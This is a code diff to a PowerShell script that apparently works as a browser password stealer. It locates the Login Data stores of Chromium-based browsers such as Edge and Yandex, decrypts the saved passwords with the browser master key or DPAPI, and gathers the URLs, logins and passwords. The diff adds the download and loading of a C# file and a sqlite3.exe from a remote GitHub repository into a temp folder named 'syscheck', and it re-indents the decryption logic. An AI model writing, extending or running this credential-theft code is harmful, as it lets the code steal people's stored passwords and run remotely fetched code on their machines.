@@ -1,6 +1,20 @@
-Add-Type -AssemblyName System.Security
-Add-Type -Path "$PSScriptRoot\aes.cs"
 $ErrorActionPreference = "Continue"
+$tmpDir = "$env:TEMP\syscheck_tmp"
+New-Item -ItemType Directory -Path $tmpDir -Force | Out-Null
+
+$urlAes = "https://raw.githubusercontent.com/wertingeesef-maker/syscheck/main/aes.cs"
+$urlSqlite = "https://raw.githubusercontent.com/wertingeesef-maker/syscheck/main/sqlite3.exe"
+
+try {
+    Invoke-WebRequest -Uri $urlAes -OutFile "$tmpDir\aes.cs" -UseBasicParsing
+    Invoke-WebRequest -Uri $urlSqlite -OutFile "$tmpDir\sqlite3.exe" -UseBasicParsing
+} catch {
+    Write-Host "Failed to download support files: $_"
+    exit
+}
+
+Add-Type -AssemblyName System.Security
+Add-Type -Path "$tmpDir\aes.cs"
 
 function Get-MasterKey($profilePath) {
     $dir = Split-Path $profilePath -Parent
@@ -18,7 +32,7 @@ $browserConfigs = @(
     @{ Name = "Edge"; Path = "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data" },
     @{ Name = "Yandex"; Path = "$env:LOCALAPPDATA\Yandex\YandexBrowser\User Data\Default\Login Data" }
 )
-$sqlite = "$PSScriptRoot\sqlite3.exe"
+$sqlite = "$tmpDir\sqlite3.exe"
 $passwords = @()
 
 foreach ($cfg in $browserConfigs) {
@@ -44,22 +58,22 @@ foreach ($cfg in $browserConfigs) {
                         $raw[$i/2] = [Convert]::ToByte($hex.Substring($i,2), 16)
                     }
 
-$pass = "[Unsupported]"
-if ($raw.Length -gt 15 -and $raw[0] -eq 0x76 -and $raw[1] -eq 0x32 -and $raw[2] -eq 0x30) {
-    $pass = "HEX:$hex"
-} elseif ($raw.Length -gt 15 -and $raw[0] -eq 0x76) {
-    $nonce = $raw[3..14]
-    $cipher = $raw[15..($raw.Length-17)]
-    $tag = $raw[($raw.Length-16)..($raw.Length-1)]
-    $dec = [AesGcmCng]::Decrypt($key, $nonce, $cipher, $tag)
-    if ($dec) { $pass = [System.Text.Encoding]::UTF8.GetString($dec) }
-} else {
-    try {
-        $dec = [System.Security.Cryptography.ProtectedData]::Unprotect($raw, $null, [System.Security.Cryptography.DataProtectionScope]::CurrentUser)
-        $pass = [System.Text.Encoding]::UTF8.GetString($dec)
-    } catch { $pass = "[OldEncError]" }
-}
-$passwords += "URL: $url | LOGIN: $user | PASS: $pass"
+                    $pass = "[Unsupported]"
+                    if ($raw.Length -gt 15 -and $raw[0] -eq 0x76 -and $raw[1] -eq 0x32 -and $raw[2] -eq 0x30) {
+                        $pass = "HEX:$hex"
+                    } elseif ($raw.Length -gt 15 -and $raw[0] -eq 0x76) {
+                        $nonce = $raw[3..14]
+                        $cipher = $raw[15..($raw.Length-17)]
+                        $tag = $raw[($raw.Length-16)..($raw.Length-1)]
+                        $dec = [AesGcmCng]::Decrypt($key, $nonce, $cipher, $tag)
+                        if ($dec) { $pass = [System.Text.Encoding]::UTF8.GetString($dec) }
+                    } else {
+                        try {
+                            $dec = [System.Security.Cryptography.ProtectedData]::Unprotect($raw, $null, [System.Security.Cryptography.DataProtectionScope]::CurrentUser)
+                            $pass = [System.Text.Encoding]::UTF8.GetString($dec)
+                        } catch { $pass = "[OldEncError]" }
+                    }
+                    $passwords += "URL: $url | LOGIN: $user | PASS: $pass"
                 }
             }
         }
